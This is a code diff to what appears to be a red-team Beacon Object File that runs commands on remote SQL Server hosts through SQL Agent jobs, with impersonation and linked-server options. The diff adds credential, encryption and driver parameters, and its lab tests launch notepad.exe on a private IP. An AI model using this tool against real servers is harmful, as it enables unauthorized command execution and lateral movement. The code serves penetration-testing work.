@@ -5,7 +5,7 @@
 #include "sql_agent.c"
 
 
-void ExecuteAgentCommand(char* server, char* database, char* link, char* impersonate, char* command)
+void ExecuteAgentCommand(char* server, char* user, char* password, char* database, char* link, char* impersonate, char* command, BOOL encrypt, char* driver)
 {
     SQLHENV env			 = NULL;
     SQLHSTMT stmt 		 = NULL;
@@ -17,11 +17,11 @@ void ExecuteAgentCommand(char* server, char* database, char* link, char* imperso
 
     if (link == NULL)
 	{
-		dbc = ConnectToSqlServer(&env, server, database);
+		dbc = ConnectToSqlServer(&env, server, user, password, database, encrypt, driver);
 	}
 	else
 	{
-		dbc = ConnectToSqlServer(&env, server, NULL);
+		dbc = ConnectToSqlServer(&env, server, user, password, NULL, encrypt, driver);
 	}
 
     if (dbc == NULL) {
@@ -168,10 +168,14 @@ VOID go(
 ) 
 {
 	char* server;
+	char* user;
+	char* password;
 	char* database;
 	char* link;
 	char* impersonate;
 	char* command;
+	BOOL encrypt	= TRUE;
+	char* driver 	= NULL;
 
 	//
 	// parse beacon args 
@@ -180,15 +184,22 @@ VOID go(
 	BeaconDataParse(&parser, Buffer, Length);
 	
 	server	 	= BeaconDataExtract(&parser, NULL);
+	user	 	= BeaconDataExtract(&parser, NULL);
+	password 	= BeaconDataExtract(&parser, NULL);
 	database 	= BeaconDataExtract(&parser, NULL);
 	link 		= BeaconDataExtract(&parser, NULL);
 	impersonate = BeaconDataExtract(&parser, NULL);
 	command 	= BeaconDataExtract(&parser, NULL);
+	encrypt = BeaconDataInt(&parser) == 0;
+	driver = BeaconDataExtract(&parser, NULL);
 
 	server = *server == 0 ? "localhost" : server;
+	user = *user == 0 ? NULL : user;
+	password = *password == 0 ? NULL : password;
 	database = *database == 0 ? "master" : database;
 	link = *link  == 0 ? NULL : link;
 	impersonate = *impersonate == 0 ?  NULL : impersonate;
+	driver = (driver == NULL || *driver == 0) ? NULL : driver;
 
 	if(!bofstart())
 	{
@@ -200,7 +211,7 @@ VOID go(
 		return;
 	}
 	
-	ExecuteAgentCommand(server, database, link, impersonate, command);
+	ExecuteAgentCommand(server, user, password, database, link, impersonate, command, encrypt, driver);
 
 	printoutput(TRUE);
 };
@@ -213,13 +224,13 @@ int main()
 	// GOAD uses SQLExpress so turning to makeshift lab here
 	//
 	internal_printf("============ BASE TEST ============\n\n");
-	ExecuteAgentCommand("192.168.0.215", "master", NULL, NULL, "notepad.exe");
+	ExecuteAgentCommand("192.168.0.215", NULL, NULL, "master", NULL, NULL, "notepad.exe", TRUE, NULL);
 
 	internal_printf("\n\n============ IMPERSONATE TEST ============\n\n");
-	ExecuteAgentCommand("192.168.0.215", "master", NULL, "sa", "notepad.exe");
+	ExecuteAgentCommand("192.168.0.215", NULL, NULL, "master", NULL, "sa", "notepad.exe", TRUE, NULL);
 
 	internal_printf("\n\n============ LINK TEST ============\n\n");
-	ExecuteAgentCommand("192.168.0.215", "master", "TRETOGOR", NULL, "notepad.exe");
+	ExecuteAgentCommand("192.168.0.215", NULL, NULL, "master", "TRETOGOR", NULL, "notepad.exe", TRUE, NULL);
 }
 
 #endif
